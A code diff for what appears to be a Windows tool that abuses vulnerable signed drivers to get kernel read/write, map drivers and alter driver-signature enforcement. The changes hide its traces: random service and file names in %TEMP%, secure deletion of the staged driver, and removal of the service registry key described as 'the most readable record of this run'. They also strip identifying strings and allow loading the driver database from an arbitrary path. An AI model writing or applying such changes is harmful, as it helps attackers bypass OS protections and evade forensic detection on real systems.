@@ -215,9 +215,34 @@ BOOL KDUProvLoadVulnerableDriver(
         return FALSE;
 
     //
-    // Load driver.
+    // Use a random service key instead of the well known name from the
+    // providers database. Some providers call this routine twice, keep the
+    // first generated name so unload always matches.
     //
-    ntStatus = supLoadDriver(lpDriverName, lpFullFileName, FALSE);
+    if (Context->ServiceName[0] == 0)
+        supRandomHexName(L"s", Context->ServiceName, RTL_NUMBER_OF(Context->ServiceName));
+
+    //
+    // Load driver. Prefer the random service key; some third-party drivers
+    // resolve their own service entry by name, so retry with the original
+    // provider name if the randomized load fails.
+    //
+    ntStatus = supLoadDriver(
+        (Context->ServiceName[0] != 0) ? Context->ServiceName : lpDriverName,
+        lpFullFileName,
+        FALSE);
+
+    if (!NT_SUCCESS(ntStatus) &&
+        Context->ServiceName[0] != 0 &&
+        _strcmpi(Context->ServiceName, lpDriverName) != 0)
+    {
+        StringCchCopyW(Context->ServiceName,
+            RTL_NUMBER_OF(Context->ServiceName),
+            lpDriverName);
+
+        ntStatus = supLoadDriver(lpDriverName, lpFullFileName, FALSE);
+    }
+
     if (NT_SUCCESS(ntStatus)) {
         supPrintfEvent(kduEventInformation,
             "[+] Vulnerable driver \"%ws\" loaded\r\n", lpDriverName);
@@ -226,7 +251,7 @@ BOOL KDUProvLoadVulnerableDriver(
     else {
 
         supShowHardError("[!] Unable to load vulnerable driver", ntStatus);
-        DeleteFile(lpFullFileName);
+        supSecurelyDeleteFile(lpFullFileName);
     }
 
     return bLoaded;
@@ -370,13 +395,33 @@ void KDUProvStopVulnerableDriver(
 )
 {
     NTSTATUS ntStatus;
-    LPWSTR lpDriverName = Context->Provider->LoadData->DriverName;
+    LPCWSTR lpDriverName;
     LPWSTR lpFullFileName = Context->DriverFileName;
+
+    lpDriverName = (Context->ServiceName[0] != 0) ?
+        Context->ServiceName :
+        Context->Provider->LoadData->DriverName;
 
     ntStatus = supUnloadDriver(lpDriverName, TRUE);
     if (!NT_SUCCESS(ntStatus)) {
 
         supShowHardError("[!] Unable to unload vulnerable driver", ntStatus);
+
+        //
+        // Even when the unload fails the service key must not survive: it is
+        // the most readable record of this run.
+        //
+        {
+            WCHAR szKey[MAX_PATH + 64];
+
+            if (SUCCEEDED(StringCchPrintfW(szKey,
+                RTL_NUMBER_OF(szKey),
+                L"System\\CurrentControlSet\\Services\\%ws",
+                lpDriverName)))
+            {
+                supRegDeleteKeyTree(HKEY_LOCAL_MACHINE, szKey);
+            }
+        }
 
     }
     else {
@@ -385,12 +430,17 @@ void KDUProvStopVulnerableDriver(
             "[+] Vulnerable driver \"%ws\" unloaded\r\n",
             lpDriverName);
 
-        if (supDeleteFileWithWait(1000, 5, lpFullFileName))
-            printf_s("[+] Vulnerable driver file removed\r\n");
-
         Context->ProviderState = StateUnloaded;
 
     }
+
+    //
+    // Overwrite and remove the staged image in both outcomes. When the unload
+    // failed the file is still mapped and the delete will not succeed, but the
+    // attempt costs nothing.
+    //
+    if (supSecurelyDeleteFile(lpFullFileName))
+        printf_s("[+] Vulnerable driver file removed\r\n");
 }
 
 /*
@@ -583,20 +633,35 @@ static HINSTANCE KDUProviderLoadExternalDb(
     HINSTANCE hInstance;
     KDU_DB_VERSION* pVersionInfo;
     PKDU_DB pTable;
+    WCHAR szDbPath[MAX_PATH * 2];
+    LPCWSTR lpDbPath = DRV64DLL;
+    DWORD cchDbPath;
 
     *ProviderTable = NULL;
 
+    //
+    // Allow the database to live outside of the loader directory under an
+    // arbitrary name. The loader removes it together with the temporary
+    // directory after use.
+    //
+    cchDbPath = GetEnvironmentVariableW(L"HWIDLOAD_DB",
+        szDbPath,
+        RTL_NUMBER_OF(szDbPath));
+
+    if (cchDbPath > 0 && cchDbPath < RTL_NUMBER_OF(szDbPath))
+        lpDbPath = szDbPath;
+
     SetDllDirectory(NULL);
-    hInstance = LoadLibraryEx(DRV64DLL, NULL, DONT_RESOLVE_DLL_REFERENCES);
+    hInstance = LoadLibraryExW(lpDbPath, NULL, DONT_RESOLVE_DLL_REFERENCES);
     if (hInstance == NULL)
         return NULL;
 
-    printf_s("[+] Drivers database \"%ws\" loaded at 0x%p\r\n", DRV64DLL, hInstance);
+    printf_s("[+] Drivers database \"%ws\" loaded at 0x%p\r\n", lpDbPath, hInstance);
 
     pVersionInfo = (KDU_DB_VERSION*)GetProcAddress(hInstance, "gVersion");
     pTable = (PKDU_DB)GetProcAddress(hInstance, "gProvTable");
 
-    if (!KDUProviderValidateDb("KDUEXT", pVersionInfo, pTable)) {
+    if (!KDUProviderValidateDb("DBEXT", pVersionInfo, pTable)) {
         FreeLibrary(hInstance);
         return NULL;
     }
@@ -622,7 +687,7 @@ static HINSTANCE KDUProviderLoadEmbeddedDb(
     *ProviderTable = NULL;
     hInstance = GetModuleHandle(NULL);
 
-    if (!KDUProviderValidateDb("KDUEMB",
+    if (!KDUProviderValidateDb("DBEMB",
         &gVersionEmbedded,
         &gProvTableEmbedded))
     {
@@ -703,6 +768,26 @@ HINSTANCE KDUProviderLoadDB(
     return hInstance;
 }
 
+/*
+* KDUProviderUnloadDB
+*
+* Purpose:
+*
+* Release the external providers database and forget its table. The caller is
+* responsible for removing the database file once the module is unloaded.
+*
+*/
+VOID KDUProviderUnloadDB(
+    VOID
+)
+{
+    if (g_KduDbModule && g_KduDbModule != GetModuleHandle(NULL))
+        FreeLibrary(g_KduDbModule);
+
+    g_KduDbModule = NULL;
+    gProvTable = NULL;
+}
+
 BOOL KDUpRwHandlersAreSet(
     _In_opt_ PVOID ReadHandler,
     _In_opt_ PVOID WriteHandler
@@ -713,7 +798,7 @@ BOOL KDUpRwHandlersAreSet(
     {
 
         supPrintfEvent(kduEventError, "[!] Abort: selected provider does not support arbitrary kernel read/write or\r\n"\
-            "\tKDU interface is not implemented for these methods.\r\n");
+            "\tinterface is not implemented for these methods.\r\n");
 
         return FALSE;
 
@@ -763,7 +848,7 @@ BOOL KDUProviderVerifyActionType(
         if (Provider->LoadData->RootTableFromLowStub && Provider->Callbacks.VirtualToPhysical == NULL) {
 
             supPrintfEvent(kduEventError, "[!] Abort: selected provider does not support memory translation or\r\n"\
-                "\tKDU interface is not implemented for these methods.\r\n");
+                "\tinterface is not implemented for these methods.\r\n");
 
             return FALSE;
         }
@@ -789,7 +874,7 @@ BOOL KDUProviderVerifyActionType(
 
             if (bFirstTry == FALSE && bSecondTry == FALSE) {
                 supPrintfEvent(kduEventError, "[!] Abort: selected provider does not support arbitrary kernel read/write or\r\n"\
-                    "\tKDU interface is not implemented for these methods.\r\n");
+                    "\tinterface is not implemented for these methods.\r\n");
                 return FALSE;
             }
 
@@ -802,7 +887,7 @@ BOOL KDUProviderVerifyActionType(
         if (Provider->Callbacks.OpenProcess == NULL) {
 
             supPrintfEvent(kduEventError, "[!] Abort: selected provider does not support arbitrary process handle acquisition or\r\n"\
-                "\tKDU interface is not implemented for this method.\r\n");
+                "\tinterface is not implemented for this method.\r\n");
             return FALSE;
 
         }
@@ -858,7 +943,7 @@ BOOL KDUProviderVerifyActionType(
         if (Provider->Callbacks.MapDriver == NULL) {
 
             supPrintfEvent(kduEventError, "[!] Abort: selected provider does not support driver mapping or\r\n"\
-                "\tKDU interface is not implemented for these methods.\r\n");
+                "\tinterface is not implemented for these methods.\r\n");
 
             bResult = FALSE;
 
@@ -875,7 +960,7 @@ BOOL KDUProviderVerifyActionType(
 
             supPrintfEvent(kduEventError,
                 "[!] Abort: selected provider does not support changing DSE values or\r\n"\
-                "\tKDU interface is not implemented for this method.\r\n");
+                "\tinterface is not implemented for this method.\r\n");
 
             bResult = FALSE;
 
@@ -1149,12 +1234,12 @@ PKDU_CONTEXT WINAPI KDUProviderCreate(
             Context->Victim = &g_KDUVictims[victimId];
         }
 
-        PUNICODE_STRING CurrentDirectory = &NtCurrentPeb()->ProcessParameters->CurrentDirectory.DosPath;
-        SIZE_T length = 64 +
-            (_strlen(provLoadData->DriverName) * sizeof(WCHAR)) +
-            CurrentDirectory->Length;
-
-        Context->DriverFileName = (LPWSTR)supHeapAlloc(length);
+        //
+        // Extract the vulnerable driver under a random name in %TEMP% instead
+        // of the current directory. The file is overwritten and removed after
+        // the driver is unloaded.
+        //
+        Context->DriverFileName = (LPWSTR)supHeapAlloc((MAX_PATH * 2) * sizeof(WCHAR));
         if (Context->DriverFileName == NULL) {
             supHeapFree(Context);
             Context = NULL;
@@ -1168,16 +1253,9 @@ PKDU_CONTEXT WINAPI KDUProviderCreate(
             Context->MaximumUserModeAddress = supQueryMaximumUserModeAddress();
             Context->MemoryTag = supSelectNonPagedPoolTag();
 
-            length = CurrentDirectory->Length / sizeof(WCHAR);
-
-            _strncpy(Context->DriverFileName,
-                length,
-                CurrentDirectory->Buffer,
-                length);
-
-            _strcat(Context->DriverFileName, TEXT("\\"));
-            _strcat(Context->DriverFileName, provLoadData->DriverName);
-            _strcat(Context->DriverFileName, TEXT(".sys"));
+            supBuildRandomTempFile(L".tmp",
+                Context->DriverFileName,
+                MAX_PATH * 2);
 
             if (Context->Provider->Callbacks.StartVulnerableDriver(Context)) {
 
